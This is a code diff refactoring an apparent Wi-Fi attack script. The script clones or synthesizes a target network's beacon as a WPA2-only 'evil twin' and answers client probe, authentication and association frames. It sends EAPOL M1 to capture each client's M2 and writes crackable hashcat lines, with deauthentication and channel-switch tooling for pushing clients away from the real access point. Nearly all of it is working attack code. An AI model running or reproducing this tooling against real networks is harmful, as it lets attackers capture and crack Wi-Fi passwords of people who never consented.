@@ -15,7 +15,6 @@ import argparse
 import asyncio
 import logging
 import os
-import struct
 import sys
 import tempfile
 import time
@@ -31,10 +30,11 @@ sys.path.insert(0, str(Path(__file__).resolve().parent.parent.parent / "src"))
 from wifit3.device.manager import wlan_ifaces
 from wifit3.chips.driver import FakeMacSupport
 from wifit3.dot11 import build_deauth
-from wifit3.dot11.ap import Encryption, beacon_clone, auth_resp, assoc_resp, eapol_m1
-from wifit3.dot11.probe import probe_resp
+from wifit3.dot11.ap import (
+    BssConfig, Encryption, auth_resp, assoc_resp, build_beacon, build_probe_response, eapol_m1,
+    parse_bss_config,
+)
 from wifit3.dot11.csa import build_csa_beacon
-from wifit3.dot11.ie import ssid_ie, rates_ie, ext_rates_ie, ds_param_ie, GENERIC_RSN_IE
 from wifit3.dot11.rsn import AKM_PSK
 from wifit3.models import Handshake, HandshakeMessage
 from wifit3.crack.hc22000_format import eapol_hashlines
@@ -55,16 +55,8 @@ def _mac_str(b: bytes) -> str:
     return ":".join(f"{x:02x}" for x in b)
 
 
-def _restamp_tsf(beacon: bytes) -> bytes:
-    return beacon[:24] + struct.pack("<Q", int(time.time() * 1_000_000)) + beacon[32:]
-
-
-def _synth_beacon(bssid: bytes, ssid: str, channel: int) -> bytes:
-    """Fallback WPA2-PSK beacon when the real one can't be captured (AP out of range)."""
-    hdr = b"\x80\x00" + b"\x00\x00" + _BCAST + bssid + bssid + b"\x00\x00"
-    fixed = struct.pack("<Q", 0) + struct.pack("<H", _BEACON_INTERVAL_TU) + b"\x11\x04"
-    tags = (ssid_ie(ssid.encode("utf-8")) + rates_ie() + ds_param_ie(channel) + ext_rates_ie() + GENERIC_RSN_IE)
-    return hdr + fixed + tags
+def _tsf() -> int:
+    return int(time.time() * 1_000_000)
 
 
 async def capture_beacon(iface, bssid: str, channel: int, timeout: float) -> bytes | None:
@@ -94,17 +86,13 @@ class ApResponder:
     records the client's M2, and writes the crackable WPA*02 line. The stateful campaign
     version (campaigns/eviltwin) lands later; this proves the mechanism."""
 
-    def __init__(self, iface, bssid: bytes, ssid: str, channel: int, beacon_frame: bytes,
-                 twin_beacon: bytes, out_path: Path):
+    def __init__(self, iface, bss: BssConfig, beacon_frame: bytes, out_path: Path):
         self.iface = iface
-        self.bssid = bssid
-        self.bssid_str = _mac_str(bssid)
-        self.ssid = ssid
-        self.channel = channel
+        self.bss = bss
+        self.bssid_str = _mac_str(bss.bssid)
+        self.ssid = bss.ssid.decode("utf-8", "replace")
         self.beacon_frame = beacon_frame
-        self.twin_beacon = twin_beacon
         self.out_path = out_path
-        self._probe_resp = probe_resp(bssid, ssid, channel)
         self.anonce: dict[bytes, bytes] = {}          # client -> ANonce we sent in M1
         self.captured: set[bytes] = set()
         self.stats = {"probe": 0, "auth": 0, "assoc": 0, "m2": 0}
@@ -124,15 +112,13 @@ class ApResponder:
         if subtype == 0x04:                           # probe request
             ssid = getattr(pkt, "ssid", None)
             if ssid in (None, "", self.ssid):
-                frame = self._probe_resp[:4] + client + self._probe_resp[10:]
-                self._send(frame, "probe", client)
-        elif addr1 != self.bssid:                     # auth/assoc must be to us
+                self._send(build_probe_response(self.bss, client, _tsf()), "probe", client)
+        elif addr1 != self.bss.bssid:                 # auth/assoc must be to us
             return
         elif subtype == 0x0B:                         # authentication
-            self._send(auth_resp(self.bssid, client), "auth", client)
+            self._send(auth_resp(self.bss.bssid, client), "auth", client)
         elif subtype in (0x00, 0x02):                 # (re)association request
-            self._send(assoc_resp(self.bssid, client, channel=self.channel, reassoc=subtype == 0x02,
-                                  twin_beacon=self.twin_beacon), "assoc", client)
+            self._send(assoc_resp(self.bss, client, reassoc=subtype == 0x02), "assoc", client)
             self._send_m1(client)
 
     def _send(self, frame: bytes, kind: str, client: bytes) -> None:
@@ -143,7 +129,7 @@ class ApResponder:
     def _send_m1(self, client: bytes) -> None:
         anonce = os.urandom(32)
         self.anonce[client] = anonce
-        asyncio.create_task(self.iface.send_no_wait(eapol_m1(self.bssid, client, anonce, replay=1)))
+        asyncio.create_task(self.iface.send_no_wait(eapol_m1(self.bss.bssid, client, anonce, replay=1)))
         print(f"[#] M1    -> {_mac_str(client)} (ANonce {anonce[:4].hex()}...)")
 
     def _on_eapol(self, pkt, client: bytes) -> None:
@@ -155,7 +141,7 @@ class ApResponder:
         self.stats["m2"] += 1
         print(f"[#] M2    <- {_mac_str(client)} #{self.stats['m2']} (SNonce {(pkt.nonce or b'')[:4].hex()}...)")
         hs = self._assemble(client, anonce, pkt)
-        lines = eapol_hashlines(self.ssid.encode("utf-8"), hs)
+        lines = eapol_hashlines(self.bss.ssid, hs)
         if not lines:
             print(f"[-] M2 from {_mac_str(client)} did not form a crackable pair")
             return
@@ -168,7 +154,7 @@ class ApResponder:
             print(f"    {line}")
 
     def _assemble(self, client: bytes, anonce: bytes, m2) -> Handshake:
-        m1_frame = eapol_m1(self.bssid, client, anonce, replay=1)
+        m1_frame = eapol_m1(self.bss.bssid, client, anonce, replay=1)
         hs = Handshake(bssid=self.bssid_str, client_mac=_mac_str(client),
                        beacon_frame=self.beacon_frame, akm_offered=[AKM_PSK])
         hs.messages.append(HandshakeMessage(
@@ -182,9 +168,9 @@ class ApResponder:
         return hs
 
 
-async def _beacon_loop(iface, twin: bytes) -> None:
+async def _beacon_loop(iface, bss: BssConfig) -> None:
     while True:
-        await iface.send_no_wait(_restamp_tsf(twin))
+        await iface.send_no_wait(build_beacon(bss, _tsf()))
         await asyncio.sleep(_BEACON_PERIOD_S)
 
 
@@ -261,12 +247,14 @@ async def main(a) -> None:
     if real is None:
         print(f"[-] no beacon from {a.bssid} in {a.capture_timeout}s; synthesizing a twin beacon")
         ssid = a.ssid or "FakeAP-Test"
-        twin = _synth_beacon(twin_bssid, ssid, a.channel)
+        bss = BssConfig(twin_bssid, ssid.encode("utf-8"), a.channel, Encryption.WPA2_PSK)
+        twin = build_beacon(bss, _tsf())
         beacon_frame = twin
     else:
         ssid = a.ssid or _ssid_of(real) or "FakeAP-Test"
-        twin = beacon_clone(real, a.channel, twin_bssid, encryption=Encryption.WPA2_PSK,
-                            ssid=a.ssid.encode() if a.ssid else None)
+        bss = parse_bss_config(real, a.channel, twin_bssid, encryption=Encryption.WPA2_PSK,
+                               ssid=a.ssid.encode("utf-8") if a.ssid else None)
+        twin = build_beacon(bss, int.from_bytes(real[24:32], "little"))
         beacon_frame = real
         print(f"[+] cloned real beacon ({len(real)} B) -> WPA2-only twin ({len(twin)} B) "
               f"bssid {_mac_str(twin_bssid)}, ssid '{ssid}'")
@@ -278,12 +266,12 @@ async def main(a) -> None:
         return
     print(f"[+] armed: hardware ACKs frames to {armed} on ch {a.channel}")
 
-    responder = ApResponder(apcard, twin_bssid, ssid, a.channel, beacon_frame, twin, Path(a.out))
+    responder = ApResponder(apcard, bss, beacon_frame, Path(a.out))
     apcard.register_rx_callback(responder.on_rx)
     print(f"[*] beaconing '{ssid}' (WPA2-PSK) on ch {a.channel} as {armed}")
     print(f"[*] writing captures to {a.out}. Ctrl-C to stop.\n")
 
-    tasks = [asyncio.create_task(_beacon_loop(apcard, twin))]
+    tasks = [asyncio.create_task(_beacon_loop(apcard, bss))]
     if a.punt != "none" and txcard is None:
         print("[-] --punt needs a --txcard; continuing beacon-only (no punt)")
     elif a.punt != "none":
